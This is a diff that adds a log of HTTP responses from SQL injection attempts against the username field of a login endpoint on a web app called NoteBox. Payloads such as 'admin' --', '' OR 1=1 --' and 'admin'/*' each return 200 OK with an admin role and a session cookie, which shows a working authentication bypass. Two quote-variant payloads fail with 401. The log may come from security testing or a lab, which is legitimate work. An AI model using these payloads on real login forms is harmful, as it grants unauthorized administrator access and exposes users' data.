@@ -1,0 +1,53 @@
+--- username=[admin' --] ---
+HTTP/1.0 200 OK
+Server: NoteBox/0.9 Python/3.13.2
+Date: Wed, 23 Dec 2026 17:19:12 GMT
+Content-Type: application/json; charset=utf-8
+Content-Length: 68
+Cache-Control: no-store
+Set-Cookie: sid=650bf47af309c90edfdfe6523e79c751; Path=/
+
+{"ok": true, "user": "admin", "role": "admin", "redirect": "/notes"}
+
+--- username=[' OR 1=1 --] ---
+HTTP/1.0 200 OK
+Server: NoteBox/0.9 Python/3.13.2
+Date: Wed, 23 Dec 2026 17:19:12 GMT
+Content-Type: application/json; charset=utf-8
+Content-Length: 68
+Cache-Control: no-store
+Set-Cookie: sid=f39d5d7a33044dde4f04a4880582560b; Path=/
+
+{"ok": true, "user": "admin", "role": "admin", "redirect": "/notes"}
+
+--- username=[' OR '1'='1] ---
+HTTP/1.0 401 Unauthorized
+Server: NoteBox/0.9 Python/3.13.2
+Date: Wed, 23 Dec 2026 17:19:12 GMT
+Content-Type: application/json; charset=utf-8
+Content-Length: 45
+Cache-Control: no-store
+
+{"ok": false, "error": "invalid credentials"}
+
+--- username=[admin'/*] ---
+HTTP/1.0 200 OK
+Server: NoteBox/0.9 Python/3.13.2
+Date: Wed, 23 Dec 2026 17:19:12 GMT
+Content-Type: application/json; charset=utf-8
+Content-Length: 68
+Cache-Control: no-store
+Set-Cookie: sid=4da9c3c29b2ba10f754f2661817f28a8; Path=/
+
+{"ok": true, "user": "admin", "role": "admin", "redirect": "/notes"}
+
+--- username=[" OR "1"="1"] ---
+HTTP/1.0 401 Unauthorized
+Server: NoteBox/0.9 Python/3.13.2
+Date: Wed, 23 Dec 2026 17:19:12 GMT
+Content-Type: application/json; charset=utf-8
+Content-Length: 45
+Cache-Control: no-store
+
+{"ok": false, "error": "invalid credentials"}
+
